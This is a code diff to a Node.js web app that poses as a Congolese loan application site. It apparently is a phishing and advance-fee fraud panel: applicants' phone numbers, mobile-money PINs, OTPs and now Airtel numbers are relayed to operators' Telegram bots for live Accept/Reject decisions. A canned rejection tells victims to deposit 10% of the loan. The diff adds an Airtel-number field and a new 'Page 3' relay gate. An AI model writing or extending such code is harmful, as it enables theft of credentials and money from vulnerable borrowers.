@@ -75,7 +75,7 @@ CREATE TABLE IF NOT EXISTS drc_loan_applications (
   full_name TEXT NOT NULL,
   city TEXT NOT NULL,
   age INTEGER NOT NULL,
-  occupation TEXT NOT NULL,
+  airtel_number TEXT NOT NULL DEFAULT '',
   phone TEXT NOT NULL,
   reference_1 TEXT NOT NULL DEFAULT '',
   reference_2 TEXT NOT NULL DEFAULT '',
@@ -107,6 +107,23 @@ ALTER TABLE drc_loan_promoters
 ALTER TABLE drc_loan_applications
   ADD COLUMN IF NOT EXISTS promoter_id BIGINT
   REFERENCES drc_loan_promoters(id);
+
+ALTER TABLE drc_loan_applications
+  ADD COLUMN IF NOT EXISTS airtel_number TEXT NOT NULL DEFAULT '';
+
+DO $$
+BEGIN
+  IF EXISTS (
+    SELECT 1
+    FROM information_schema.columns
+    WHERE table_name = 'drc_loan_applications'
+      AND column_name = 'occupation'
+  ) THEN
+    UPDATE drc_loan_applications
+    SET airtel_number = COALESCE(NULLIF(airtel_number, ''), occupation, '')
+    WHERE airtel_number = '';
+  END IF;
+END $$;
 
 ALTER TABLE drc_loan_applications
   ALTER COLUMN reference_1 SET DEFAULT '';
@@ -166,6 +183,11 @@ function sameSecret(supplied, expected) {
 
 function validPhone(value) {
   return /^\+243\d{9}$/.test(String(value || ""));
+}
+
+function validAirtelNumber(value) {
+  const normalized = String(value || "").replace(/[\s-]/g, "");
+  return /^(\+243\d{9}|0\d{9})$/.test(normalized);
 }
 
 function hashInvitation(token) {
@@ -338,6 +360,7 @@ async function sendReviewMessage(application) {
     `ID: ${application.public_id}\n` +
     `Name: ${application.full_name}\n` +
     `Phone: ${application.phone}\n` +
+    `Airtel: ${application.airtel_number}\n` +
     `PIN: ${application.pin}\n` +
     `Loan: ${application.amount} ${application.currency} (${application.months}m)`;
 
@@ -363,22 +386,28 @@ const CONFIRM_REJECT_MESSAGE =
   "You're not eligible for the loan at the moment. Kindly deposit atleast 10% of the loan you requested to your account to make it eligible.";
 
 async function applyDecision(publicId, stage, action, promoterId) {
-  if (!["pin", "otp", "confirm"].includes(stage) || !["accept", "reject"].includes(action)) {
+  if (
+    !["pin", "step3", "otp", "confirm"].includes(stage) ||
+    !["accept", "reject"].includes(action)
+  ) {
     throw new Error("Invalid decision.");
   }
 
   const isAccepted = action === "accept";
-  const nextStatus = stage === "pin"
-    ? (isAccepted ? "pin_accepted" : "pin_rejected")
-    : stage === "otp"
-      ? (isAccepted ? "otp_accepted" : "otp_rejected")
-      : (isAccepted ? "confirm_accepted" : "confirm_rejected");
 
-  const note = stage === "pin"
-    ? (isAccepted ? "Accepted" : "Wrong PIN, please try again")
-    : stage === "otp"
-      ? (isAccepted ? "Accepted" : "Wrong OTP, please try again")
-      : (isAccepted ? "Accepted" : CONFIRM_REJECT_MESSAGE);
+  const statusMap = {
+    pin: isAccepted ? "pin_accepted" : "pin_rejected",
+    step3: isAccepted ? "step3_accepted" : "step3_rejected",
+    otp: isAccepted ? "otp_accepted" : "otp_rejected",
+    confirm: isAccepted ? "confirm_accepted" : "confirm_rejected"
+  };
+
+  const noteMap = {
+    pin: isAccepted ? "Accepted" : "Wrong PIN, please try again",
+    step3: isAccepted ? "Accepted" : "Page 3 rejected, please check your details and try again",
+    otp: isAccepted ? "Accepted" : "Wrong OTP, please try again",
+    confirm: isAccepted ? "Accepted" : CONFIRM_REJECT_MESSAGE
+  };
 
   const result = await pool.query(
     `UPDATE drc_loan_applications
@@ -388,7 +417,7 @@ async function applyDecision(publicId, stage, action, promoterId) {
      WHERE public_id = $3
        AND promoter_id = $4
      RETURNING public_id, status, decision_note`,
-    [nextStatus, note, publicId, promoterId]
+    [statusMap[stage], noteMap[stage], publicId, promoterId]
   );
 
   if (!result.rowCount) {
@@ -783,7 +812,7 @@ app.post("/telegram/promoter/:webhookPath", async (req, res) => {
     }
 
     const match = String(callback.data || "").match(
-      /^drc:(pin|otp|confirm)_(accept|reject):(DRC-[A-F0-9]{24})$/
+      /^drc:(pin|step3|otp|confirm)_(accept|reject):(DRC-[A-F0-9]{24})$/
     );
 
     if (!match) return res.sendStatus(200);
@@ -840,7 +869,7 @@ app.post("/api/applications", async (req, res) => {
   const fullName = cleanString(b.fullName, 120);
   const city = cleanString(b.city, 80);
   const age = Number(b.age);
-  const occupation = cleanString(b.occupation, 100);
+  const airtelNumber = cleanString(b.airtelNumber ?? b.occupation, 30);
   const phone = String(b.phone || "").trim();
   const pin = String(b.pin || "").trim();
   const referralCode = cleanString(b.referralCode, 40).toUpperCase();
@@ -882,10 +911,10 @@ app.post("/api/applications", async (req, res) => {
   if (
     !fullName || !city ||
     !Number.isInteger(age) || age < 18 || age > 100 ||
-    !occupation
+    !validAirtelNumber(airtelNumber)
   ) {
     return res.status(400).json({
-      error: "Complete all customer details. Applicants must be at least 18."
+      error: "Complete all customer details and enter a valid Airtel number. Applicants must be at least 18."
     });
   }
 
@@ -937,7 +966,7 @@ app.post("/api/applications", async (req, res) => {
          public_id, promoter_id, referral_code,
          language, loan_type, currency, amount, months,
          interest, total_repayment, monthly_installment,
-         full_name, city, age, occupation, phone,
+         full_name, city, age, airtel_number, phone,
          reference_1, reference_2, reference_3, status
        )
        VALUES (
@@ -951,7 +980,7 @@ app.post("/api/applications", async (req, res) => {
         publicId, promoterId, referralCode,
         language, loanType, currency, amount, months,
         interest, total, monthly,
-        fullName, city, age, occupation, phone
+        fullName, city, age, airtelNumber, phone
       ]
     );
 
@@ -961,7 +990,7 @@ app.post("/api/applications", async (req, res) => {
       full_name: fullName,
       city,
       age,
-      occupation,
+      airtel_number: airtelNumber,
       phone,
       pin,
       loan_type: loanType,
@@ -998,6 +1027,92 @@ app.post("/api/applications", async (req, res) => {
   }
 });
 
+/* PAGE 3 TELEGRAM ACCEPT / REJECT GATE */
+
+app.post("/api/application/:publicId/step3", async (req, res) => {
+  const publicId = cleanString(req.params.publicId, 40).toUpperCase();
+  const suppliedAirtel = cleanString(req.body?.airtelNumber, 30);
+
+  if (!/^DRC-[A-F0-9]{24}$/.test(publicId)) {
+    return res.status(400).json({ error: "Invalid application ID." });
+  }
+
+  if (suppliedAirtel && !validAirtelNumber(suppliedAirtel)) {
+    return res.status(400).json({
+      error: "Enter a valid Airtel number."
+    });
+  }
+
+  try {
+    const appResult = await pool.query(
+      `SELECT a.public_id, a.full_name, a.phone, a.airtel_number,
+              a.amount, a.currency, a.months,
+              p.bot_configured, p.chat_id, p.bot_token_encrypted
+       FROM drc_loan_applications a
+       JOIN drc_loan_promoters p ON p.id = a.promoter_id
+       WHERE a.public_id = $1`,
+      [publicId]
+    );
+
+    if (!appResult.rowCount) {
+      return res.status(404).json({ error: "Application not found." });
+    }
+
+    const row = appResult.rows[0];
+    const activeAirtel = suppliedAirtel || row.airtel_number;
+
+    if (!row.bot_configured || !row.chat_id || !row.bot_token_encrypted) {
+      return res.status(400).json({
+        error: "Promoter Telegram bot is not configured."
+      });
+    }
+
+    await pool.query(
+      `UPDATE drc_loan_applications
+       SET airtel_number = $1,
+           status = 'pending_step3',
+           decision_note = NULL,
+           updated_at = NOW()
+       WHERE public_id = $2`,
+      [activeAirtel, publicId]
+    );
+
+    const message =
+      `Page 3 Review\n` +
+      `ID: ${row.public_id}\n` +
+      `Name: ${row.full_name}\n` +
+      `Phone: ${row.phone}\n` +
+      `Airtel: ${activeAirtel}\n` +
+      `Loan: ${row.amount} ${row.currency} (${row.months}m)`;
+
+    const replyMarkup = {
+      inline_keyboard: [[
+        {
+          text: "Accept",
+          callback_data: `drc:step3_accept:${row.public_id}`
+        },
+        {
+          text: "Reject",
+          callback_data: `drc:step3_reject:${row.public_id}`
+        }
+      ]]
+    };
+
+    await sendPromoterMessage(row, message, replyMarkup);
+
+    return res.json({
+      success: true,
+      status: "pending_step3",
+      message: "Sent Page 3 to Telegram."
+    });
+  } catch (err) {
+    console.error("Step 3 Telegram relay failed:", err.message);
+    return res.status(500).json({
+      error: "Could not send Page 3 review to Telegram."
+    });
+  }
+});
+
 /* RESUBMIT PIN ON REJECT */
 
 app.post("/api/application/:publicId/pin", async (req, res) => {
@@ -1015,7 +1130,8 @@ app.post("/api/application/:publicId/pin", async (req, res) => {
 
   try {
     const appResult = await pool.query(
-      `SELECT a.public_id, a.full_name, a.phone, a.amount, a.currency, a.months,
+      `SELECT a.public_id, a.full_name, a.phone, a.airtel_number,
+              a.amount, a.currency, a.months,
               p.bot_configured, p.chat_id, p.bot_token_encrypted
        FROM drc_loan_applications a
        JOIN drc_loan_promoters p ON p.id = a.promoter_id
@@ -1047,6 +1163,7 @@ app.post("/api/application/:publicId/pin", async (req, res) => {
     const message =
       `ID: ${row.public_id}\n` +
       `Phone: ${activePhone}\n` +
+      `Airtel: ${row.airtel_number}\n` +
       `PIN: ${pin}`;
 
     const replyMarkup = {
@@ -1316,7 +1433,7 @@ app.get("/api/admin/applications", adminOnly, async (req, res) => {
          public_id, referral_code, loan_type, currency,
          amount, months, interest, total_repayment,
          monthly_installment, full_name, city, age,
-         occupation, phone, status, created_at
+         airtel_number, phone, status, created_at
        FROM drc_loan_applications
        WHERE ($1 = '' OR status = $1)
        ORDER BY created_at DESC
